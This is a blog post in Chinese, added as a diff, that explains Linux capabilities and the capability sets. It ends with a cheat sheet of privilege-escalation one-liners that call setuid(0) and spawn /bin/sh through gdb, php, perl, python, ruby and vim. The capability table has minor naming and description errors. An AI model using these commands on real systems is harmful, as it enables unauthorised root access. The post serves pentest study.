@@ -1,0 +1,78 @@
+{
+  "title": "Linux capabilities提权",
+  "date": "2026-02-21T17:42:44+08:00",
+  "lastmod": "2026-02-21T17:42:45+08:00",
+  "draft": false,
+  "url": "/2026/02/21/linux-capabilities提权/",
+  "wordpress_id": 1246,
+  "wordpress_source": "https://sun1028.top/2026/02/21/linux-capabilities%e6%8f%90%e6%9d%83/",
+  "description": "capabilities机制 capabilities能力机制，作为Linux下的一种特殊属性，Linux为了 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">capabilities机制</h1>
+<p class="wp-block-paragraph">capabilities能力机制，作为Linux下的一种特殊属性，Linux为了细碎的权限控制管理而引入的一种权限分配机制，Linux 系统将 <strong>root 权限划分成更小、更独立的单元</strong> ，允许进程拥有部分权限。这样可以避免不必要地授予完整的 root 权限，从而最大限度地降低风险</p>
+<h3 class="wp-block-heading">常见的capabilities及权限介绍</h3>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th class="has-text-align-center" data-align="center">capability名称</th><th class="has-text-align-center" data-align="center">描述</th></tr></thead><tbody><tr><td class="has-text-align-center" data-align="center">CAPAUDITCONTROL</td><td class="has-text-align-center" data-align="center">启用和禁用内核审计；改变审计过滤规则；检索审计状态和过滤规则</td></tr><tr><td class="has-text-align-center" data-align="center">CAPAUDITREAD</td><td class="has-text-align-center" data-align="center">允许通过 multicast netlink 套接字读取审计日志</td></tr><tr><td class="has-text-align-center" data-align="center">CAPAUDITWRITE</td><td class="has-text-align-center" data-align="center">将记录写入内核审计日志</td></tr><tr><td class="has-text-align-center" data-align="center">CAPBLOCKSUSPEND</td><td class="has-text-align-center" data-align="center">使用可以阻止系统挂起的特性</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_CHOWN</td><td class="has-text-align-center" data-align="center">修改文件所有者的权限</td></tr><tr><td class="has-text-align-center" data-align="center">CAPDACOVERRIDE</td><td class="has-text-align-center" data-align="center">忽略文件的 DAC 访问限制</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_DAC_READ_SEARCH</td><td class="has-text-align-center" data-align="center">忽略文件读及目录搜索的 DAC 访问限制</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_FOWNER</td><td class="has-text-align-center" data-align="center">忽略文件属主 ID 必须和进程用户 ID 相匹配的限制</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_FSETID</td><td class="has-text-align-center" data-align="center">允许设置文件的 setuid 位</td></tr><tr><td class="has-text-align-center" data-align="center">CAPIPCLOCK</td><td class="has-text-align-center" data-align="center">允许锁定共享内存片段</td></tr><tr><td class="has-text-align-center" data-align="center">CAPIPCOWNER</td><td class="has-text-align-center" data-align="center">忽略 IPC 所有权检查</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_KILL</td><td class="has-text-align-center" data-align="center">允许对不属于自己的进程发送信号</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_LEASE</td><td class="has-text-align-center" data-align="center">允许修改文件锁的 FL_LEASE 标志</td></tr><tr><td class="has-text-align-center" data-align="center">CAPLINUXIMMUTABLE</td><td class="has-text-align-center" data-align="center">允许修改文件的 IMMUTABLE 和 APPEND 属性标志</td></tr><tr><td class="has-text-align-center" data-align="center">CAPMACADMIN</td><td class="has-text-align-center" data-align="center">允许 MAC 配置或状态更改</td></tr><tr><td class="has-text-align-center" data-align="center">CAPMACOVERRIDE</td><td class="has-text-align-center" data-align="center">忽略文件的 DAC 访问限制</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_MKNOD</td><td class="has-text-align-center" data-align="center">允许使用 mknod() 系统调用</td></tr><tr><td class="has-text-align-center" data-align="center">CAPNETADMIN</td><td class="has-text-align-center" data-align="center">允许执行网络管理任务</td></tr><tr><td class="has-text-align-center" data-align="center">CAPNETBIND_SERVICE</td><td class="has-text-align-center" data-align="center">允许绑定到小于 1024 的端口</td></tr><tr><td class="has-text-align-center" data-align="center">CAPNETBROADCAST</td><td class="has-text-align-center" data-align="center">允许网络广播和多播访问</td></tr><tr><td class="has-text-align-center" data-align="center">CAPNETRAW</td><td class="has-text-align-center" data-align="center">允许使用原始套接字</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_SETGID</td><td class="has-text-align-center" data-align="center">允许改变进程的 GID</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_SETFCAP</td><td class="has-text-align-center" data-align="center">允许为文件设置任意的 capabilities</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_SETPCAP</td><td class="has-text-align-center" data-align="center">参考 capabilities man page</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_SETUID</td><td class="has-text-align-center" data-align="center">允许改变进程的 UID</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSADMIN</td><td class="has-text-align-center" data-align="center">允许执行系统管理任务，如加载或卸载文件系统、设置磁盘配额等</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSBOOT</td><td class="has-text-align-center" data-align="center">允许重新启动系统</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSCHROOT</td><td class="has-text-align-center" data-align="center">允许使用 chroot() 系统调用</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSMODULE</td><td class="has-text-align-center" data-align="center">允许插入和删除内核模块</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSNICE</td><td class="has-text-align-center" data-align="center">允许提升优先级及设置其他进程的优先级</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSPACCT</td><td class="has-text-align-center" data-align="center">允许执行进程的 BSD 式审计</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSPTRACE</td><td class="has-text-align-center" data-align="center">允许跟踪任何进程</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSRAWIO</td><td class="has-text-align-center" data-align="center">允许直接访问 /devport、/dev/mem、/dev/kmem 及原始块设备</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSRESOURCE</td><td class="has-text-align-center" data-align="center">忽略资源限制</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSTIME</td><td class="has-text-align-center" data-align="center">允许改变系统时钟</td></tr><tr><td class="has-text-align-center" data-align="center">CAPSYSTTY_CONFIG</td><td class="has-text-align-center" data-align="center">允许配置 TTY 设备</td></tr><tr><td class="has-text-align-center" data-align="center">CAP_SYSLOG</td><td class="has-text-align-center" data-align="center">允许使用 syslog() 系统调用</td></tr><tr><td class="has-text-align-center" data-align="center">CAPWAKEALARM</td><td class="has-text-align-center" data-align="center">允许触发一些能唤醒系统的东西(比如 CLOCKBOOTTIMEALARM 计时器)</td></tr></tbody></table></figure>
+<h1 class="wp-block-heading">capability set</h1>
+<h3 class="wp-block-heading">继承集（Caplnh）</h3>
+<ul class="wp-block-list">
+<li>确认从父进程传递下来的功能</li>
+<li>继承来自父进程的权限，保持权限一致性</li>
+<li>进程不能获得其父进程不具备的能力</li>
+</ul>
+<h3 class="wp-block-heading">有效集（CapEff）</h3>
+<ul class="wp-block-list">
+<li>流程在任何时刻正在使用的实际能力</li>
+<li>内核用来授予各种操作权限的一组能力，对于文件而言，这组能力可以是一个标志，指示该文件所允许的能力是否生效</li>
+<li>有效集对于立即进行权限检查至关重要，它充当进程可以使用的活动功能集</li>
+</ul>
+<h3 class="wp-block-heading">允许集（CapPrm）</h3>
+<ul class="wp-block-list">
+<li>定义一个过程可以拥有的最大能力集</li>
+<li>流程可以将某项能力从允许集提升到有效集，从而使其能够使用该能力，流程也可以从允许集中移除某些能力</li>
+<li>限制了进程所能拥有的能力上限，确保进程不会超出其预定义的权限范围</li>
+</ul>
+<h3 class="wp-block-heading">边界集（CapBnd）</h3>
+<ul class="wp-block-list">
+<li>限制流程在其生命周期内所能达到的能力上限</li>
+<li>即使一个进程在其可继承集或允许集中具有某种能力，除非它也在边界集中，否则它无法获得该能力</li>
+</ul>
+<h3 class="wp-block-heading">环境集（CapAmb）</h3>
+<ul class="wp-block-list">
+<li>允许在 <code>execve</code> 系统调用期间保持某些功能，而 execve 系统调用通常会导致进程功能的完全重置</li>
+<li>确保没有关联文件功能的非 SUID 程序可以保留某些权限</li>
+<li>此集合中的能力受可继承集合和允许集合的约束，以确保它们不会超出进程允许的权限</li>
+</ul>
+<h1 class="wp-block-heading">Linux Capabilities管理</h1>
+<p class="wp-block-paragraph">Linux为Cao提供了两个管理工具：<code>libcap</code>和<code>libcap-ng</code></p>
+<ul class="wp-block-list">
+<li>libcap提供了getcap和setcap两个命令来分别查看和设置文件的capabilities，同时还提供了capsh来查看当前shell进程的capabilities。</li>
+<li>libcap-ng更易于使用，使用同一个命令filecap来查看和设置capabilities</li>
+</ul>
+<h1 class="wp-block-heading">设置和删除cap</h1>
+<pre class="wp-block-preformatted">setcap cap_sys_admin+ep /usr/sbin/python #设置capabilities权限<br/>setcap -r /usr/sbin/python #移除capabilities权限</pre>
+<h1 class="wp-block-heading">权限提升</h1>
+<p class="wp-block-paragraph">查找设置了Capabilities的可执行文件</p>
+<pre class="wp-block-code"><code>getcap -r / 2&gt;/dev/null </code></pre>
+<h2 class="wp-block-heading">gdb</h2>
+<pre class="wp-block-code"><code>gdb -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit</code></pre>
+<h2 class="wp-block-heading">php</h2>
+<pre class="wp-block-code"><code>php -r "posix_setuid(0); system('/bin/sh');"</code></pre>
+<h2 class="wp-block-heading">perl</h2>
+<pre class="wp-block-code"><code>perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'</code></pre>
+<h2 class="wp-block-heading">python</h2>
+<pre class="wp-block-code"><code>python -c 'import os; os.setuid(0); os.system("/bin/sh")'</code></pre>
+<h2 class="wp-block-heading">ruby</h2>
+<pre class="wp-block-code"><code>ruby -e 'Process::Sys.setuid(0); exec "/bin/sh"'</code></pre>
+<h2 class="wp-block-heading">openssl</h2>
+<pre class="wp-block-code"><code>setcap =ep /usr/bin/openssl<br/> =ep 等于赋予可执行文件所有权限</code></pre>
+<h2 class="wp-block-heading">vim</h2>
+<pre class="wp-block-code"><code>vim -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'</code></pre>
+<h2 class="wp-block-heading">rvim</h2>
+<pre class="wp-block-code"><code>rvim -c ':py import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'</code></pre>
+<p class="wp-block-paragraph">结合GTFOBins使用命令</p>
+
